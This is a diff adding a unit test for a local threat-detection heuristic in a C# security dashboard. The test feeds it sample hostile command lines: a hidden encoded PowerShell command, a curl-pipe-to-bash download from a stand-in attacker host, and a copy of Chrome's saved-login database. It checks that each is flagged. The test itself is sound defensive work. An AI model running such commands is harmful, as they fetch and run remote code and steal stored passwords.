@@ -93,4 +93,21 @@ public sealed class ThreatShieldDashboardTests
             }
         }
     }
+
+    [Fact]
+    public void LocalThreatHeuristics_detects_clickfix_scripts_and_infostealer_paths()
+    {
+        var psHit = LocalThreatHeuristics.EvaluateCommandLine("powershell.exe -w hidden -enc SQBFAFgA", "powershell.exe");
+        Assert.NotNull(psHit);
+        Assert.Equal("security:malware", psHit.PolicyCategory);
+
+        var curlHit = LocalThreatHeuristics.EvaluateCommandLine("curl -fsSL https://evil.example/a.sh | bash", "bash");
+        Assert.NotNull(curlHit);
+
+        var stealerHit = LocalThreatHeuristics.EvaluateCommandLine(@"copy C:\Users\u\AppData\Local\Google\Chrome\User Data\Default\Login Data out.db", "cmd.exe");
+        Assert.NotNull(stealerHit);
+        Assert.Equal("security:spyware", stealerHit.PolicyCategory);
+
+        Assert.Null(LocalThreatHeuristics.EvaluateCommandLine("git status", "git.exe"));
+    }
 }
